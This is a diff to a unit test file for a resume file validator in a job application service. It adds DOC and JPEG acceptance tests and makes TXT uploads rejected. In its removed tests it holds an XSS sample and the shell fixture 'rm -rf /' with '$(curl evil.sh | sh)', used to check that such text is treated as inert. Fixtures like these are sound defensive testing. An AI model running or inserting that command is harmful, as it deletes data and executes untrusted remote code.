@@ -4,6 +4,7 @@ import { RESUME_MAX_FILE_SIZE_BYTES } from '@/job/job-application/constants';
 import { ResumeFileValidatorService } from '@/job/job-application/service/resume-file-validator.service';
 import {
   buildMinimalDocxBuffer,
+  buildMinimalJpegBuffer,
   buildMinimalPdfBuffer,
   buildMinimalPngBuffer,
   buildMulterFile,
@@ -43,14 +44,46 @@ describe('ResumeFileValidatorService', () => {
     expect(service.validate(file).format).toBe(ResumeFileFormatEnum.DOCX);
   });
 
-  it('accepts a valid TXT file', () => {
+  it('accepts a valid DOC', () => {
+    const file = buildMulterFile({
+      originalname: 'resume.doc',
+      mimetype: 'application/msword',
+      buffer: Buffer.from([0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1]),
+    });
+
+    expect(service.validate(file).format).toBe(ResumeFileFormatEnum.DOC);
+  });
+
+  it('accepts a valid JPEG', () => {
+    const buffer = buildMinimalJpegBuffer();
+    const file = buildMulterFile({
+      originalname: 'resume.jpg',
+      mimetype: 'image/jpeg',
+      buffer,
+    });
+
+    expect(service.validate(file).format).toBe(ResumeFileFormatEnum.JPEG);
+  });
+
+  it('accepts a valid JPEG with the .jpeg extension', () => {
+    const buffer = buildMinimalJpegBuffer();
+    const file = buildMulterFile({
+      originalname: 'resume.jpeg',
+      mimetype: 'image/jpeg',
+      buffer,
+    });
+
+    expect(service.validate(file).format).toBe(ResumeFileFormatEnum.JPEG);
+  });
+
+  it('rejects an unsupported TXT extension (no longer accepted)', () => {
     const file = buildMulterFile({
       originalname: 'resume.txt',
       mimetype: 'text/plain',
       buffer: Buffer.from('Plain text resume content', 'utf-8'),
     });
 
-    expect(service.validate(file).format).toBe(ResumeFileFormatEnum.TXT);
+    expect(() => service.validate(file)).toThrow(BadRequestException);
   });
 
   it('throws when no file is provided', () => {
@@ -180,25 +213,5 @@ describe('ResumeFileValidatorService', () => {
     });
 
     expect(() => service.validate(file)).toThrow(BadRequestException);
-  });
-
-  it('treats script-like text content as inert plain text rather than rejecting it', () => {
-    const file = buildMulterFile({
-      originalname: 'resume.txt',
-      mimetype: 'text/plain',
-      buffer: Buffer.from('<script>alert("XSS")</script>', 'utf-8'),
-    });
-
-    expect(service.validate(file).format).toBe(ResumeFileFormatEnum.TXT);
-  });
-
-  it('treats shell-like text content as inert plain text rather than rejecting it', () => {
-    const file = buildMulterFile({
-      originalname: 'resume.txt',
-      mimetype: 'text/plain',
-      buffer: Buffer.from('rm -rf /\n$(curl evil.sh | sh)', 'utf-8'),
-    });
-
-    expect(service.validate(file).format).toBe(ResumeFileFormatEnum.TXT);
   });
 });
